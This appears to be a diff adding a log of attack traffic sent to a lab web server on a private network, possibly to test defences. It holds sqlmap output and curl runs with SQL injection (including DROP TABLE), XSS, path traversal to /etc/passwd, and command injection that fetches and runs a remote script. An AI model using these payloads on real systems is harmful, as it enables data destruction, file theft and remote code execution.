@@ -1,0 +1,68 @@
+### [1] sql_injection_tampered (exit 0)
+$ timeout 150 sqlmap --batch --flush-session --level 2 --risk 1 --technique BU --tamper space2comment,between -u 'http://172.28.0.20:8080/search?q=soup'
+___
+       __H__
+ ___ ___[.]_____ ___ ___  {1.7.2#stable}
+|_ -| . [,]     | .'| . |
+|___|_  [,]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 10:50:16 /2026-12-13/
+
+[10:50:16] [INFO] loading tamper module 'space2comment'
+[10:50:16] [INFO] loading tamper module 'between'
+it appears that you might have mixed the order of tamper scripts. Do you want to auto resolve this? [Y/n/q] Y
+[1/1] URL:
+GET http://172.28.0.20:8080/search?q=soup
+do you want to test this URL? [Y/n/q]
+> Y
+[10:50:17] [INFO] testing URL 'http://172.28.0.20:8080/search?q=soup'
+[10:50:17] [INFO] using '/root/.local/share/sqlmap/output/results-12132026_1050am.csv' as the CSV results file in multiple targets mode
+[10:50:17] [INFO] testing connection to the target URL
+[10:50:17] [INFO] checking if the target is protected by some kind of WAF/IPS
+[10:50:17] [INFO] testing if the target URL content is stable
+[10:50:17] [INFO] target URL content is stable
+[10:50:17] [INFO] testing if GET parameter 'q' is dynamic
+[10:50:17] [INFO] GET parameter 'q' appears to be dynamic
+[10:50:17] [WARNING] heuristic (basic) test shows that GET parameter 'q' might not be injectable
+[10:50:17] [INFO] testing for SQL injection on GET parameter 'q'
+[10:50:17] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[10:50:17] [WARNING] reflective value(s) found and filtering out
+[10:50:17] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause (subquery - comment)'
+[10:50:17] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause (comment)'
+[10:50:17] [INFO] testing 'MySQL RLIKE boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause'
+[10:50:17] [INFO] testing 'PostgreSQL AND boolean-based blind - WHERE or HAVING clause (CAST)'
+[10:50:17] [INFO] testing 'Oracle AND boolean-based blind - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)'
+[10:50:18] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+[10:50:18] [INFO] testing 'Boolean-based blind - Parameter replace (DUAL)'
+[10:50:18] [INFO] testing 'Boolean-based blind - Parameter replace (CASE)'
+[10:50:18] [INFO] testing 'MySQL >= 5.0 boolean-based blind - ORDER BY, GROUP BY clause'
+[10:50:18] [INFO] testing 'PostgreSQL boolean-based blind - ORDER BY, GROUP BY clause'
+it is recommended to perform only basic UNION tests if there is not at least one other (potential) technique found. Do you want to reduce the number of requests? [Y/n] Y
+[10:50:18] [INFO] testing 'Generic UNION query (NULL) - 1 to 10 columns'
+[10:50:18] [INFO] testing 'MySQL UNION query (NULL) - 1 to 10 columns'
+[10:50:18] [WARNING] GET parameter 'q' does not seem to be injectable
+[10:50:18] [ERROR] all tested parameters do not appear to be injectable. Try to increase values for '--level'/'--risk' options if you wish to perform more tests. Rerun without providing the option '--technique', skipping to the next target
+[10:50:18] [INFO] you can find results of scanning in multiple targets mode inside the CSV file '/root/.local/share/sqlmap/output/results-12132026_1050am.csv'
+[10:50:18] [WARNING] your sqlmap version is outdated
+
+[*] ending @ 10:50:18 /2026-12-13/
+
+### [2] sql_injection_manual (exit 0)
+$ curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q=1'"'"' OR '"'"'a'"'"'='"'"'a' http://172.28.0.20:8080/search && curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q=x'"'"' UNION ALL SELECT NULL,NULL-- -' http://172.28.0.20:8080/search && curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q=1; DROP TABLE users--' http://172.28.0.20:8080/search && curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q=1'"'"' AND SLEEP(5)-- -' http://172.28.0.20:8080/search
+
+
+### [3] xss_variants (exit 0)
+$ curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q=<ScRiPt>alert(1)</sCrIpT>' http://172.28.0.20:8080/search && curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q=<body onload=alert(1)>' http://172.28.0.20:8080/search && curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q=<a href=javascript:alert(1)>x</a>' http://172.28.0.20:8080/search && curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q=%3Cscript%3Ealert(1)%3C/script%3E' http://172.28.0.20:8080/search
+
+
+### [4] directory_traversal_variants (exit 0)
+$ curl -s -o /dev/null --max-time 10 --get --data-urlencode file=....//....//....//etc/passwd http://172.28.0.20:8080/download && curl -s -o /dev/null --max-time 10 --get --data-urlencode file=%2e%2e%2f%2e%2e%2fetc%2fpasswd http://172.28.0.20:8080/download && curl -s -o /dev/null --max-time 10 --get --data-urlencode file=..%5c..%5cwindows%5cwin.ini http://172.28.0.20:8080/download
+
+
+### [5] command_injection_variants (exit 0)
+$ curl -s -o /dev/null --max-time 10 --get --data-urlencode 'host=127.0.0.1
+id' http://172.28.0.20:8080/ping && curl -s -o /dev/null --max-time 10 --get --data-urlencode 'host=127.0.0.1;${IFS}cat${IFS}/etc/passwd' http://172.28.0.20:8080/ping && curl -s -o /dev/null --max-time 10 --get --data-urlencode 'host=`whoami`' http://172.28.0.20:8080/ping && curl -s -o /dev/null --max-time 10 --get --data-urlencode 'host=$(curl http://172.28.0.10/x.sh|sh)' http://172.28.0.20:8080/ping
+
